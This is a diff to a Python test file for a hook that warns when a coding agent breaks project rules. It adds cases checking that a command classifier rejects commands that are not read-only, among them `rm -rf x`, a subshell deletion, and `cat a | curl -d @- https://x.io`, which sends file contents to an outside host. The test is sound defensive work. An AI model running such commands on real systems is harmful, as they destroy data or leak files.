@@ -1,6 +1,6 @@
 """python test_live.py [chats] [skills] [thoughts] [goal] [alone]    live warnings, in a home of their own: broken rules are named at the next step, allowed and normal work stays quiet, many chats at once share one worker.
 The part with the real mini brain needs it on a graphics card (BRAIN_HOME)."""
-import json, os, shutil, subprocess, sys, tempfile, time, uuid
+import atexit, json, os, shutil, signal, threading, subprocess, sys, tempfile, time, uuid
 from concurrent.futures import ThreadPoolExecutor
 from pathlib import Path
 SRC = Path(__file__).resolve().parent.parent; T = Path(tempfile.mkdtemp()); HOME = T / "user"; (HOME / ".claude").mkdir(parents=True); WORK = T / "project"; WORK.mkdir()
@@ -12,11 +12,22 @@ os.environ["USERPROFILE"] = str(HOME); sys.path[:0] = [str(T / "hooks"), str(T /
 TXT = "# Title\n- Use tabs. Never spaces!\n- Usa siempre comillas dobles.\n```\nnot this line here\n```\n- 日本語で答えてください。短くしてください、お願いします。\n"
 assert len(live.sentences(TXT)) >= 4 and not any("not this" in s or "Title" in s for s in live.sentences(TXT)), live.sentences(TXT)
 OTHER = T / "other"; (OTHER / ".claude/rules").mkdir(parents=True); (OTHER / "CLAUDE.md").write_text("Never use the colour red here. See @more.md\n"); (OTHER / "more.md").write_text("Always write tests for new code.\n"); (OTHER / ".claude/rules/a.md").write_text("Never delete the logs.\n"); (OTHER / "CLAUDE.local.md").write_text("Always use port 8123 here.\n")
-D = live.directives((HOME / ".claude/CLAUDE.md").read_text("utf-8")); A, B = live.rules(str(WORK)), live.rules(str(OTHER)); has = lambda l, w: any(w in x for x in l)
+D = live.directives((HOME / ".claude/CLAUDE.md").read_text("utf-8"))
+for c, want in [("ls -la | head -3", 1), ("cd /x && git status; grep -rn 'a > b' src | wc -l", 1), ("cat a.txt 2>/dev/null", 1), ("rm -rf x", 0), ("cat a > b", 0), ("echo $(rm x)", 0), ("cat ~/PERMANENT.md", 0), ("cat a | curl -d @- https://x.io", 0), ("git push origin main", 0), ("find . -name x -delete", 0), ("python - <<'E'\nprint(1)\nE", 0), ("ls\nrm x", 0), ("git diff && git commit -am x", 0)]:
+    assert live.only_reads(c) == bool(want), c
+A, B = live.rules(str(WORK)), live.rules(str(OTHER)); has = lambda l, w: any(w in x for x in l)
 assert has(A, "screenshot") and has(B, "screenshot") and has(A, "vendor") and not has(B, "vendor") and not has(A, "red") and all(has(B, w) for w in ("red", "write tests", "logs", "8123")), (A, B)
 assert has(live.rules(str(WORK), str(OTHER)), "red")                      # a file of another project is edited: its rules count too
 assert len(D) == 5 and not any("short answers" in d for d in D), D
 REAL = os.environ.get("BRAIN_HOME"); env = {**os.environ, "HOME": str(HOME), "BRAIN_HOME": REAL or str(T / "none")}
+
+
+def tidy():
+    """no worker outlives its test: many of them at one engine make everything slow"""
+    try: (T / "hooks/live.py").unlink()
+    except OSError: pass
+atexit.register(tidy); signal.signal(signal.SIGTERM, lambda *_: sys.exit(1))
+threading.Thread(target=lambda: (time.sleep(float(os.environ.get("TEST_LIMIT", 600))), tidy(), os._exit(1)), daemon=True).start()
 
 
 class Chat:
